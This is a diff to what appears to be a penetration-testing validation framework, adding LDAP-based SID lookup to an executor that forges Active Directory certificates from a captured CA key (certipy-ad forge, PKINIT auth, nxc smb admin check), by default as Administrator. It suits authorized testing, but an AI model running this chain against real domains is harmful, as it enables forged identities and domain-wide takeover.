@@ -11,7 +11,7 @@ import re
 import tempfile
 from pathlib import Path
 
-from .. import netresolve, proof, states
+from .. import netresolve, probes, proof, states
 from ..recommend import ParamSpec, values
 from ._credential_common import _SnapshotPath
 from .adcs_esc1 import _RE_AUTH_OK, _RE_CCACHE
@@ -20,6 +20,31 @@ from .forge_common import _reauth_identity_ok, _shred
 
 
 _SID = re.compile(r"^S-1-5-21-\d+-\d+-\d+-\d+$")
+_LDAP_RESPONSE = re.compile(r"\[\+\]\s*Response for object:", re.I)
+
+
+def _ldap_escape(value: str) -> str:
+    """Escape an account label before inserting it into an LDAP filter."""
+    return "".join({"\\": r"\5c", "*": r"\2a", "(": r"\28",
+                    ")": r"\29", "\0": r"\00"}.get(char, char) for char in value)
+
+
+def _lookup_user_sid(ctx, account: str) -> tuple[str | None, StepRecord]:
+    """Resolve exactly one matching account's full SID, or fail closed."""
+    cfg = ctx.config
+    ldap_filter = f"(sAMAccountName={_ldap_escape(account)})"
+    argv = ["nxc", "ldap", cfg.dc_ip, *netresolve.nxc_auth_flags(cfg),
+            "--query", ldap_filter, "sAMAccountName objectSid"]
+    res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s)
+    out = probes._text(res)
+    name = probes._extract_attr(out, "sAMAccountName")
+    sid = probes._extract_attr(out, "objectSid")
+    found = (res.returncode == 0 and not res.timed_out and not res.error
+             and len(_LDAP_RESPONSE.findall(out)) == 1
+             and name is not None and name.casefold() == account.casefold()
+             and sid is not None and bool(_SID.fullmatch(sid)))
+    return (sid if found else None,
+            StepRecord("resolve_user_sid", found, redact_argv(argv), res.returncode))
 
 
 class GoldenCertExecutor(ValidationExecutor):
@@ -49,8 +74,9 @@ class GoldenCertExecutor(ValidationExecutor):
         return [
             ParamSpec("forged_user", "free", "UPN of the principal to forge.",
                       e.get("forged_user") or "Administrator", "Must match the target SID."),
-            ParamSpec("user_sid", "free", "Full SID of the forged principal.",
-                      e.get("user_sid") or "", "A full user SID binds the certificate to the identity."),
+            ParamSpec("user_sid", "free", "Full SID of the forged principal (optional).",
+                      e.get("user_sid") or "", "The engine resolves it from LDAP when omitted.",
+                      required=False),
             ParamSpec("reauth_target", "target_host", "Domain host for ticket-backed admin proof.",
                       e.get("reauth_target") or finding.host or ctx.config.dc_ip,
                       "The forged certificate must provide admin access to this host."),
@@ -63,7 +89,7 @@ class GoldenCertExecutor(ValidationExecutor):
         v = values(params)
         return [
             f"certipy-ad forge -ca-pfx *** -upn {v['forged_user']}@{ctx.config.domain} "
-            f"-sid {v['user_sid']} -crl ldap:///",
+            f"-sid {v['user_sid'] or '<LDAP-resolved SID>'} -crl ldap:///",
             "certipy-ad auth -pfx *** -dc-ip <DC> (PKINIT)",
             f"nxc smb {v['reauth_target']} --use-kcache (principal-bound Pwn3d terminal)",
         ]
@@ -76,19 +102,26 @@ class GoldenCertExecutor(ValidationExecutor):
         if not ca_pfx or not Path(ca_pfx).is_file():
             errors.append("ca_key_unavailable")
             return self._artifact(steps, gate, None, False, errors)
-        if not _SID.fullmatch(v["user_sid"]):
+        if v["user_sid"] and not _SID.fullmatch(v["user_sid"]):
             errors.append("invalid_user_sid")
             return self._artifact(steps, gate, None, False, errors)
 
         forged_user = v["forged_user"].split("@", 1)[0]
         upn = (v["forged_user"] if "@" in v["forged_user"]
                else f"{forged_user}@{cfg.domain}")
+        sid = v["user_sid"]
+        if not sid:
+            sid, lookup_step = _lookup_user_sid(ctx, forged_user)
+            steps.append(lookup_step)
+            if not sid:
+                errors.append("user_sid_unresolved")
+                return self._artifact(steps, gate, None, False, errors)
         Path(ctx.output_dir).mkdir(parents=True, exist_ok=True)
         with tempfile.TemporaryDirectory(prefix="golden-cert-", dir=ctx.output_dir) as scratch:
             folder = Path(scratch)
             forged_pfx = folder / "forged.pfx"
             forge_argv = ["certipy-ad", "forge", "-ca-pfx", ca_pfx, "-upn", upn,
-                          "-sid", v["user_sid"], "-crl", "ldap:///",
+                          "-sid", sid, "-crl", "ldap:///",
                           "-out", forged_pfx.name]
             try:
                 res = ctx.runner.run(forge_argv, timeout=cfg.tool_timeout_s,
